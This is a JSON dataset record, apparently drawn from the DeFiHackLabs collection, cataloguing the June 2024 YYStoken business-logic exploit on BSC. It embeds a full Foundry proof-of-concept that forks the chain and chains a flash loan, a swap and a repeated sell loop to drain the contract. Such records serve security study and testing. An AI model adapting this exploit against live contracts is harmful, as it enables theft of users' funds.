@@ -1,0 +1,28 @@
+{
+  "id": "defihack_20240608_yystoken",
+  "slug": "yystoken_businesslogicfl",
+  "vuln_type": "Business Logic Flaw",
+  "protocol_name": "YYStoken",
+  "attack_date": "2024-06-08",
+  "tags": [
+    "DeFiHackLabs",
+    "defihacklabs",
+    "real-attack",
+    "solidity"
+  ],
+  "attack_primitives": [],
+  "aliases": [],
+  "description": "YYStoken - Business Logic Flaw - Lost: $28K - Lost: $28K",
+  "poc_template": "// SPDX-License-Identifier: UNLICENSED\npragma solidity ^0.8.10;\n\nimport \"forge-std/Test.sol\";\nimport \"./../interface.sol\";\n\n// @KeyInfo - Total Lost : \t$28K\n// Attack Tx : https://app.blocksec.com/explorer/tx/bsc/0x397a09af6494c0bfcd89e010f5dd65d90f3ee1cf1ff813ce5b0c1d42a1c8dec9?line=84\n// Attacker Address : https://bscscan.com/address/0x101723def8695f5bb8d5d4aa70869c10b5ff6340\n// Attack Contract1: https://bscscan.com/address/0x832e6540da54d07cb0dfea8957be690c8eb2c6a0\n// Attack Contract2: https://bscscan.com/address/0x4192abd1466b49be9d1e99918aee99e0dbd65289\n\n \n\ninterface Isell {\n    function updateAllowance() external;\n    function sell(\n        uint256\n    ) external;\n}\n\ncontract ContractTest is Test {\n    Uni_Pair_V3 constant BUSDT_USDC = Uni_Pair_V3(0x92b7807bF19b7DDdf89b706143896d05228f3121);\n    IERC20 BUSDT = IERC20(0x55d398326f99059fF775485246999027B3197955);\n    IERC20 YYStoken = IERC20(0xE814Cc2B4DbFe652C04f2E008ced18875c76F510);\n    Uni_Pair_V2 constant Pair = Uni_Pair_V2(0x4200A9B80B1e84cF94ad8Fc28f66195BC3c37F3F);\n    IPancakeRouter Router = IPancakeRouter(payable(0x8228A4aD192d5D82189afd6e194f65edb8c76a41));\n    uint256 flashBUSDTAmount = 4_750_000 ether;\n    Isell YYStoken_Sell = Isell(0xcC0F0f41f4c4c17493517dd6c6d9DD1aDb134Fc9);\n    address invest = 0xcC0F0f41f4c4c17493517dd6c6d9DD1aDb134Fc9;\n    address Anotheraddress = 0xC772718b5206EF788D33F43A2a80a104a1867BD4;\n\n    function setUp() public {\n        vm.createSelectFork(\"bsc\", 39_436_701);\n        deal(address(BUSDT), address(this), 100 ether);\n    }\n\n    function testExploit() public {\n        BUSDT.approve(address(invest), type(uint256).max);\n        // Step1: invest，Any address that has been bound before can be used.\n        address(invest).call(abi.encodeWithSelector(bytes4(0xb9b8c246), address(Anotheraddress), 100 ether));\n\n        // Step2: Start the attack.\n\n        BUSDT_USDC.flash(address(this), flashBUSDTAmount, 0, abi.encodePacked(uint256(1)));\n        emit log_named_decimal_uint(\"After Profit: \", BUSDT.balanceOf(address(this)), 18);\n    }\n\n    function pancakeV3FlashCallback(uint256 fee0, uint256 fee1, bytes calldata data) external {\n        Pair.sync();\n        BUSDT.approve(address(Router), flashBUSDTAmount);\n\n        address[] memory path = new address[](2);\n        path[0] = address(BUSDT);\n        path[1] = address(YYStoken);\n\n        uint256[] memory amountsout = Router.getAmountsOut(4_749_900 * 10 ** 18, path);\n\n        BUSDT.transfer(address(Pair), 4_749_900 ether);\n\n        Pair.swap(0, amountsout[1], address(this), \"\");\n\n        YYStoken.approve(address(YYStoken_Sell), type(uint256).max);\n\n        uint256 sellamount = 38_584 ether;\n        uint256 bal = YYStoken.balanceOf(address(this));\n        uint256 j = 0;\n        while (YYStoken.balanceOf(address(this)) > 5000 ether) {\n            if (j == 0) {\n                YYStoken_Sell.sell(sellamount);\n            } else {\n                YYStoken_Sell.sell(YYStoken.balanceOf(address(this)));\n            }\n            j++;\n        }\n        BUSDT.transfer(msg.sender, flashBUSDTAmount * 10_001 / 10_000);\n    }\n}\n",
+  "metadata": {
+    "attacker": "",
+    "attack_contract": "",
+    "victim_contract": "",
+    "attack_tx": "",
+    "references": [],
+    "sol_path": "src/test/2024-06/YYS_exp.sol",
+    "source_repo": "DeFiHackLabs",
+    "is_unlisted": false,
+    "lost_amount": "$28K"
+  }
+}
